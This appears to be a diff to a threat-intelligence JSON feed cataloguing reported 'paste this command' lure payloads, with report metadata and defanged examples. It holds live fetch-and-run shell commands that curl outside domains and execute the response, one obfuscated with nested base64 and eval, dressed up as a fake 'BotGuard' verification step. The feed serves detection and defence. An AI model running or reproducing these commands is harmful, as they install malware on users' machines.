@@ -709,6 +709,45 @@
     ]
   },
   {
+    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ck5k262u.bennettmusiclabs.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-11-29T21:37:55.228000+00:00",
+    "LastSeen": "2026-11-29T21:37:55.228000+00:00",
+    "ReportIds": [
+      "cmx2d1qd90e1u0omleu7nk6dn"
+    ],
+    "PayloadExamples": [
+      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ck5k262u[.]bennettmusiclabs[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    ]
+  },
+  {
+    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'gif40fpj.aafilangkat.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-11-29T00:38:04.900000+00:00",
+    "LastSeen": "2026-11-29T00:38:04.900000+00:00",
+    "ReportIds": [
+      "cmx141kim06200omlqwdq0w2h"
+    ],
+    "PayloadExamples": [
+      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'gif40fpj[.]aafilangkat[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    ]
+  },
+  {
+    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'o98n39wi.aafilangkat.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-11-29T01:10:32.809000+00:00",
+    "LastSeen": "2026-11-29T01:10:32.809000+00:00",
+    "ReportIds": [
+      "cmx157bjp06j40oml87861ufz"
+    ],
+    "PayloadExamples": [
+      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'o98n39wi[.]aafilangkat[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    ]
+  },
+  {
     "Pattern": "_0475=7c627f1f;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2NvZGVzLXZlcmkuYmVlci9wLzQyY2UyOTEzNjU2MWRkYTQ1MTFjZDhmODZiMjg2NTk5ZDBhZmMyOGQ1NjJiOGZiYmJkNDZhNDdmZDU3ZTFiMDYnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
